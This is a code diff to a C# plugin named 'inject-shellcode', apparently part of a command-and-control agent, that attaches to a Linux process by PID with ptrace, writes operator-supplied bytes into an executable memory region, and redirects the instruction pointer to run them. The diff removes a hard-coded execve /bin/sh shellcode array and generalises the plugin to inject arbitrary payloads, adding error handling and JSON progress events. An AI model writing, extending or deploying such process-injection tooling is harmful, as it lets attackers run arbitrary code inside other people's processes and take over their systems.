@@ -1,13 +1,37 @@
-﻿using Agent.Interfaces;
+﻿using System.Runtime.InteropServices;
+using System.Text.Json.Serialization;
+using Agent.Interfaces;
 using Agent.Models;
-using System.Runtime.InteropServices;
-using System.Diagnostics;
 using Agent.Utilities;
-using Microsoft.Win32.SafeHandles;
-using System.Text.Json;
 
 namespace Agent
 {
+    internal sealed class LinuxInjectEvent
+    {
+        [JsonPropertyName("stage")]
+        public string Stage { get; set; } = string.Empty;
+
+        [JsonPropertyName("pid")]
+        public long Pid { get; set; }
+
+        [JsonPropertyName("address")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public string? Address { get; set; }
+
+        [JsonPropertyName("injected")]
+        [JsonIgnore(Condition = JsonIgnoreCondition.WhenWritingNull)]
+        public bool? Injected { get; set; }
+
+        [JsonPropertyName("message")]
+        public string Message { get; set; } = string.Empty;
+    }
+
+    [JsonSourceGenerationOptions(WriteIndented = false)]
+    [JsonSerializable(typeof(LinuxInjectEvent))]
+    internal partial class LinuxInjectJsonContext : JsonSerializerContext
+    {
+    }
+
     public class Plugin : IPlugin
     {
         public string Name => "inject-shellcode";
@@ -24,97 +48,186 @@ namespace Agent
 
         public async Task Execute(ServerJob job)
         {
-            Console.WriteLine(job.task.parameters);
-            InjectArgs args = WireJson.Deserialize<InjectArgs>(job.task.parameters);
-
-            if (!args.Validate(out var message))
+            InjectArgs? args;
+            try
             {
-                messageManager.AddTaskResponse(new TaskResponse()
-                {
-                    task_id = job.task.id,
-                    user_output = message,
-                    completed = true,
-                    status = "error"
-                });
+                args = WireJson.Deserialize<InjectArgs>(job.task.parameters);
+            }
+            catch (Exception e)
+            {
+                messageManager.WriteError(job.task.id, $"Failed to parse arguments: {e.Message}", "invalid_arguments");
                 return;
             }
 
-            //Create new process
-            byte[] buf = Misc.Base64DecodeToByteArray(args.asm);
+            string message = string.Empty;
+            if (args is null || !args.Validate(out message))
+            {
+                messageManager.WriteError(job.task.id, string.IsNullOrEmpty(message) ? "Invalid arguments." : message, "invalid_arguments");
+                return;
+            }
+
+            byte[] buf;
+            try
+            {
+                buf = Misc.Base64DecodeToByteArray(args.asm);
+            }
+            catch (Exception e)
+            {
+                messageManager.WriteError(job.task.id, $"Failed to decode payload bytes: {e.Message}", "invalid_base64");
+                return;
+            }
+
+            if (buf.Length == 0)
+            {
+                messageManager.WriteError(job.task.id, "Empty payload bytes.", "invalid_arguments");
+                return;
+            }
+
+            int paddedSize = (buf.Length + 7) & ~7;
+            byte[] paddedBuf = new byte[paddedSize];
+            Buffer.BlockCopy(buf, 0, paddedBuf, 0, buf.Length);
 
             int pidMax = GetProcPidMax();
-            //long victimPid = Convert.ToInt64(args[0]);
             long victimPid = (long)args.pid;
-            if (victimPid == 0 || victimPid > pidMax)
+            if (victimPid <= 0 || victimPid > pidMax)
             {
-                messageManager.WriteLine("Argument not a valid number. Aborting.", job.task.id, true, "error");
+                messageManager.WriteError(job.task.id, "Argument not a valid PID. Aborting.", "invalid_pid");
                 return;
             }
 
             // Attach to the victim process.
             if (PTrace.PtraceAttach(victimPid) < 0)
             {
-                messageManager.WriteLine($"Failed to PTRACE_ATTACH: {Marshal.GetLastWin32Error()}", job.task.id, true, "error");
-                return;
-            }
-            PTrace.Wait(null);
-
-            messageManager.WriteLine($"[*] Attach to the process with PID {victimPid}.", job.task.id, false);
-
-            // Save old register state.
-            PTrace.UserRegs oldRegs;
-            if (PTrace.PtraceGetRegs(victimPid, out oldRegs) < 0)
-            {
-                messageManager.WriteLine($"Failed to PTRACE_GETREGS: {Marshal.GetLastWin32Error()}", job.task.id, true, "error");
+                messageManager.WriteError(job.task.id, $"Failed to PTRACE_ATTACH: {Marshal.GetLastWin32Error()}", "ptrace_attach_failed");
                 return;
             }
 
-            long address = ParseMapsFile(victimPid);
-
-            int payloadSize = SHELLCODE.Length;
-            ulong[] payload = new ulong[payloadSize / 8];
-
-            messageManager.WriteLine($"[*] Injecting payload at address 0x{address:X}.", job.task.id, false);
-
-            for (int i = 0; i < payloadSize; i += 8)
+            bool continued = false;
+            try
             {
-                ulong value = BitConverter.ToUInt64(SHELLCODE, i);
-                if (PTrace.PtracePokeText(victimPid, address + i, value) < 0)
+                PTrace.Wait(null);
+
+                messageManager.WriteNdJson(
+                    job.task.id,
+                    new LinuxInjectEvent
+                    {
+                        Stage = "attached",
+                        Pid = victimPid,
+                        Message = $"Attached to process with PID {victimPid}.",
+                    },
+                    LinuxInjectJsonContext.Default.LinuxInjectEvent);
+
+                // Save old register state.
+                PTrace.UserRegs oldRegs;
+                if (PTrace.PtraceGetRegs(victimPid, out oldRegs) < 0)
                 {
-                    messageManager.WriteLine($"Failed to PTRACE_POKETEXT: {Marshal.GetLastWin32Error()}", job.task.id, true, "error");
+                    EmitNdJsonError(job.task.id, $"Failed to PTRACE_GETREGS: {Marshal.GetLastWin32Error()}", "ptrace_getregs_failed");
                     return;
                 }
+
+                long address = ParseMapsFile(victimPid);
+                if (address < 0)
+                {
+                    EmitNdJsonError(job.task.id, $"Failed to locate executable section in /proc/{victimPid}/maps.", "maps_parse_failed");
+                    return;
+                }
+
+                string hexAddress = $"0x{address:X}";
+
+                messageManager.WriteNdJson(
+                    job.task.id,
+                    new LinuxInjectEvent
+                    {
+                        Stage = "injecting",
+                        Pid = victimPid,
+                        Address = hexAddress,
+                        Message = $"Injecting payload at address {hexAddress}.",
+                    },
+                    LinuxInjectJsonContext.Default.LinuxInjectEvent);
+
+                for (int i = 0; i < paddedBuf.Length; i += 8)
+                {
+                    ulong value = BitConverter.ToUInt64(paddedBuf, i);
+                    if (PTrace.PtracePokeText(victimPid, address + i, value) < 0)
+                    {
+                        EmitNdJsonError(job.task.id, $"Failed to PTRACE_POKETEXT: {Marshal.GetLastWin32Error()}", "ptrace_poketext_failed");
+                        return;
+                    }
+                }
+
+                messageManager.WriteNdJson(
+                    job.task.id,
+                    new LinuxInjectEvent
+                    {
+                        Stage = "jumping",
+                        Pid = victimPid,
+                        Address = hexAddress,
+                        Message = "Jumping to the injected code.",
+                    },
+                    LinuxInjectJsonContext.Default.LinuxInjectEvent);
+
+                PTrace.UserRegs regs = oldRegs;
+                regs.rip = (ulong)address;
+
+                if (PTrace.PtraceSetRegs(victimPid, regs) < 0)
+                {
+                    EmitNdJsonError(job.task.id, $"Failed to PTRACE_SETREGS: {Marshal.GetLastWin32Error()}", "ptrace_setregs_failed");
+                    return;
+                }
+
+                if (PTrace.PtraceCont(victimPid, IntPtr.Zero) < 0)
+                {
+                    EmitNdJsonError(job.task.id, $"Failed to PTRACE_CONT: {Marshal.GetLastWin32Error()}", "ptrace_cont_failed");
+                    return;
+                }
+
+                continued = true;
+
+                messageManager.WriteNdJson(
+                    job.task.id,
+                    new LinuxInjectEvent
+                    {
+                        Stage = "completed",
+                        Pid = victimPid,
+                        Address = hexAddress,
+                        Injected = true,
+                        Message = "Successfully injected and jumped to the code.",
+                    },
+                    LinuxInjectJsonContext.Default.LinuxInjectEvent,
+                    completed: true);
             }
-
-            messageManager.WriteLine("[*] Jumping to the injected code.", job.task.id, true, "error");
-            PTrace.UserRegs regs = oldRegs;
-            regs.rip = (ulong)address;
-
-            if (PTrace.PtraceSetRegs(victimPid, regs) < 0)
+            catch (Exception e)
             {
-                messageManager.WriteLine($"Failed to PTRACE_SETREGS: {Marshal.GetLastWin32Error()}", job.task.id, true, "error");
-                return;
+                EmitNdJsonError(job.task.id, e.ToString(), "inject_error");
             }
-
-            if (PTrace.PtraceCont(victimPid, IntPtr.Zero) < 0)
+            finally
             {
-                messageManager.WriteLine($"Failed to PTRACE_CONT: {Marshal.GetLastWin32Error()}", job.task.id, true, "error");
-                return;
+                if (!continued)
+                {
+                    try
+                    {
+                        PTrace.ptrace(PTRACE_DETACH, victimPid, IntPtr.Zero, IntPtr.Zero);
+                    }
+                    catch
+                    {
+                    }
+                }
             }
-
-            messageManager.WriteLine("[*] Successfully injected and jumped to the code.", job.task.id, true);
-
-
         }
+
+        private void EmitNdJsonError(string taskId, string error, string code)
+        {
+            messageManager.WriteNdJson(
+                taskId,
+                new ErrorOutput { Error = error, Code = code },
+                StructuredOutputJsonContext.Default.ErrorOutput,
+                completed: true,
+                status: "error");
+        }
+
+        private const int PTRACE_DETACH = 17;
         const int PID_MAX = 32768;
         const int PID_MAX_STR_LENGTH = 64;
-
-        // http://shell-storm.org/shellcode/files/shellcode-806.php
-        static readonly byte[] SHELLCODE = new byte[]
-        {
-        0x31, 0xC0, 0x48, 0xBB, 0xD1, 0x9D, 0x96, 0x91, 0xD0, 0x8C, 0x97, 0xFF, 0x48, 0xF7,
-        0xDB, 0x53, 0x54, 0x5F, 0x99, 0x52, 0x57, 0x54, 0x5E, 0xB0, 0x3B, 0x0F, 0x05
-        };
 
         private int GetProcPidMax()
         {
@@ -127,10 +240,8 @@ namespace Agent
                     return int.Parse(pidMaxFile.ReadToEnd());
                 }
             }
-            catch (Exception ex)
+            catch
             {
-                Console.WriteLine($"Error reading {pidMaxFilePath}: {ex.Message}");
-                Console.WriteLine("Using default.");
                 return PID_MAX;
             }
         }
@@ -175,7 +286,6 @@ namespace Agent
 
             if (addressLastOccurrenceIndex == -1)
             {
-                Console.WriteLine($"Could not parse address from line '{line}'. Aborting.");
                 return -1;
             }
 
@@ -202,15 +312,13 @@ namespace Agent
                         }
                         else if (permissions.StartsWith("r-xp"))
                         {
-                            Console.WriteLine($"[*] Found section mapped with {permissions} permissions.");
                             return GetAddressFromLine(line);
                         }
                     }
                 }
             }
-            catch (Exception ex)
+            catch
             {
-                Console.WriteLine($"Error opening {mapsFileName} file: {ex.Message}");
             }
 
             return -1;
